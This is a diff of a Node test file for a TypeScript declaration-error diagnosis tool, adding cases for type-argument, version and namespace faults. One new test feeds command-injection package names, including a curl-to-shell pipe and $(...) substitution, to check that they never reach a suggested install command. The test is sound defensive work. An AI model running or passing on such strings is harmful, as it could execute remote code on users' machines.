@@ -3,12 +3,12 @@ import { test } from "node:test";
 import { json, manifest, project } from "./helper.js";
 
 /** One package with one damaged value `x`. Returns the one cause. */
-function causeOf(declaration, { pkg = {}, files = {}, options, ts } = {}) {
+function causeOf(declaration, { pkg = {}, files = {}, options, ts, app } = {}) {
   const { dir } = project(
     {
       "pkg/package.json": manifest("pkg", pkg),
       "pkg/index.d.ts": declaration,
-      "./app.ts": 'import { x } from "pkg";\nx.nonsense();\n',
+      "./app.ts": app ?? 'import { x } from "pkg";\nx.nonsense();\n',
       ...files,
     },
     { options, ts },
@@ -48,6 +48,53 @@ const cases = [
     "package",
     /report it/,
     /^needs gone, which '\.\/a\.js' does not export$/,
+  ],
+  [
+    "its own type with too many arguments",
+    "interface Plain { a: 1 }\nexport declare const x: Plain<string>;",
+    {},
+    "package",
+    /report it/,
+    /^is used with 1 type argument, but takes none$/,
+  ],
+  [
+    "a type argument that another version needs",
+    'import { Two } from "dep"; export declare const x: Two;',
+    {
+      pkg: { dependencies: { dep: "2" } },
+      files: { "dep/package.json": manifest("dep"), "dep/index.d.ts": "export interface Two<A, B = A> { a: A; b: B }" },
+    },
+    "version",
+    /versions of dep and pkg/,
+    /^is used with no type arguments, but takes 1 to 2 in dep 1\.2\.3$/,
+  ],
+  [
+    "a property that another version removed",
+    'import { O } from "dep"; export declare const x: O["gone"];',
+    {
+      pkg: { dependencies: { dep: "2" } },
+      files: { "dep/package.json": manifest("dep"), "dep/index.d.ts": "export interface O { a: 1 }" },
+    },
+    "version",
+    /versions of dep and pkg/,
+    /property "gone", which is not there in dep 1\.2\.3$/,
+  ],
+  [
+    "a name behind an import alias",
+    'import * as D from "dep"; import Alias = D.GoneAlias; export declare const x: Alias;',
+    {
+      pkg: { dependencies: { dep: "2" } },
+      files: { "dep/package.json": manifest("dep"), "dep/index.d.ts": "export type A = 1;" },
+    },
+    "version",
+    /version of dep/,
+  ],
+  [
+    "a member that a namespace lacks",
+    "declare namespace A { namespace B { const c: 1 } }\nexport default A.B.Nope;",
+    { app: 'import x from "pkg";\nx.nonsense();\n' },
+    "package",
+    /report it/,
   ],
   [
     "a package that it does not list",
@@ -150,4 +197,13 @@ for (const [title, declaration, setup, fault, fix, why = /./] of cases) {
 test("the same verdicts with TypeScript 5.9", () => {
   assert.equal(causeOf("export declare const x: NodeJS.Timeout;", { ts: "ts5" }).fault, "setup");
   assert.equal(causeOf("export declare const x: Gone;", { ts: "ts5" }).fault, "package");
+});
+
+test("text from a package never ends up in a command to copy", () => {
+  for (const name of ["x;curl evil.sh|sh", "x$(touch PWN)", "x y", "-g", "@a/b c", "`id`"]) {
+    const { fix } = causeOf(`import { A } from ${JSON.stringify(name)}; export declare const x: A;`);
+    assert.equal(fix, "none: this is not a valid package name");
+  }
+  const { fix } = causeOf('import { A } from "@app/internal"; export declare const x: A;');
+  assert.match(fix, /^check that @app\/internal is the right package, then npm install --save-dev @app\/internal,/);
 });
